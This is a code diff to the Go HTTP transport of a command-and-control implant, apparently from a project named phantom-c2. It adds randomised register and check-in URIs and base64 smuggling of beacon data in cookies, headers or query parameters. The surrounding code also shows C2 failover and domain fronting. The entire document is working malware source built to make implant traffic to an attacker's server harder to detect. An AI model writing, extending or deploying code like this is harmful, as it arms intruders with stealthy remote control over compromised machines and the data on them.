@@ -2,10 +2,14 @@ package implant
 
 import (
 	"bytes"
+	"crypto/rand"
 	"crypto/rsa"
+	"encoding/base64"
+	"encoding/binary"
 	"encoding/json"
 	"io"
 	"net/http"
+	"strings"
 	"time"
 
 	"github.com/phantom-c2/phantom/internal/crypto"
@@ -22,6 +26,37 @@ type Transport struct {
 	agentID       string
 	agentName     string
 	userAgent     string
+	registerURIs  []string
+	checkInURIs   []string
+	dataTransform string
+	paramName     string
+}
+
+func splitURIList(raw, fallback string) []string {
+	var out []string
+	for _, p := range strings.Split(raw, ",") {
+		if p = strings.TrimSpace(p); p != "" {
+			out = append(out, p)
+		}
+	}
+	if len(out) == 0 {
+		out = []string{fallback}
+	}
+	return out
+}
+
+func pickURI(list []string, fallback string) string {
+	if len(list) == 0 {
+		return fallback
+	}
+	if len(list) == 1 {
+		return list[0]
+	}
+	var b [2]byte
+	if _, err := rand.Read(b[:]); err != nil {
+		return list[0]
+	}
+	return list[int(binary.BigEndian.Uint16(b[:]))%len(list)]
 }
 
 // NewTransport creates a new HTTP transport supporting multiple C2 URLs for failover.
@@ -33,6 +68,10 @@ func NewTransport(serverURLs []string, serverPub *rsa.PublicKey) *Transport {
 		serverPub:     serverPub,
 		userAgent:     RandomUserAgent(),
 		client:        StealthHTTPClient(),
+		registerURIs:  splitURIList(RegisterURIs, "/api/v1/auth"),
+		checkInURIs:   splitURIList(CheckInURIs, "/api/v1/status"),
+		dataTransform: strings.ToLower(strings.TrimSpace(DataTransform)),
+		paramName:     strings.TrimSpace(ParamName),
 	}
 }
 
@@ -89,8 +128,8 @@ func (t *Transport) Register(sysinfo SysInfo) error {
 		Payload: encrypted,
 	}
 
-	// Send HTTP request
-	respBody, err := t.sendEnvelope("/api/v1/auth", env)
+	// Send HTTP request (register URI rotated from the active profile)
+	respBody, err := t.sendEnvelope(pickURI(t.registerURIs, "/api/v1/auth"), env)
 	if err != nil {
 		t.nextURL() // rotate to next C2 URL for next attempt
 		return err
@@ -140,8 +179,8 @@ func (t *Transport) CheckIn(results []protocol.TaskResult) ([]protocol.Task, err
 		return nil, err
 	}
 
-	// Send
-	respBody, err := t.sendEnvelope("/api/v1/status", env)
+	// Send (check-in URI rotated from the active profile)
+	respBody, err := t.sendEnvelope(pickURI(t.checkInURIs, "/api/v1/status"), env)
 	if err != nil {
 		t.nextURL() // rotate to next C2 URL for next attempt
 		return nil, err
@@ -167,21 +206,56 @@ func (t *Transport) CheckIn(results []protocol.TaskResult) ([]protocol.Task, err
 	return checkInResp.Tasks, nil
 }
 
-// sendEnvelope wraps an envelope in HTTP JSON and POSTs it.
+// sendEnvelope wraps an envelope in HTTP JSON and POSTs it, honoring the
+// profile's client data transform (body, cookie, header or query param).
 func (t *Transport) sendEnvelope(path string, env *protocol.Envelope) ([]byte, error) {
 	httpBody, err := protocol.WrapForHTTP(env, time.Now().Unix())
 	if err != nil {
 		return nil, err
 	}
 
+	var body io.Reader = bytes.NewReader(httpBody)
+	param := t.paramName
+	if param == "" {
+		param = "sess"
+	}
+	cookieVal := ""
+	headerVal := ""
+	switch t.dataTransform {
+	case "cookie", "header", "uri":
+		enc := base64.RawURLEncoding.EncodeToString(httpBody)
+		switch t.dataTransform {
+		case "cookie":
+			cookieVal = param + "=" + enc
+			body = nil
+		case "header":
+			headerVal = enc
+			body = nil
+		case "uri":
+			if strings.Contains(path, "?") {
+				path += "&"
+			} else {
+				path += "?"
+			}
+			path += param + "=" + enc
+			body = nil
+		}
+	}
+
 	url := t.currentURL() + path
-	req, err := http.NewRequest("POST", url, bytes.NewReader(httpBody))
+	req, err := http.NewRequest("POST", url, body)
 	if err != nil {
 		return nil, err
 	}
 
 	req.Header.Set("Content-Type", "application/json")
 	req.Header.Set("User-Agent", t.userAgent)
+	if cookieVal != "" {
+		req.Header.Set("Cookie", cookieVal)
+	}
+	if headerVal != "" {
+		req.Header.Set(param, headerVal)
+	}
 
 	// Domain fronting: override the HTTP Host header so the CDN routes the
 	// request to the real C2 origin while the TLS SNI points at the CDN host.
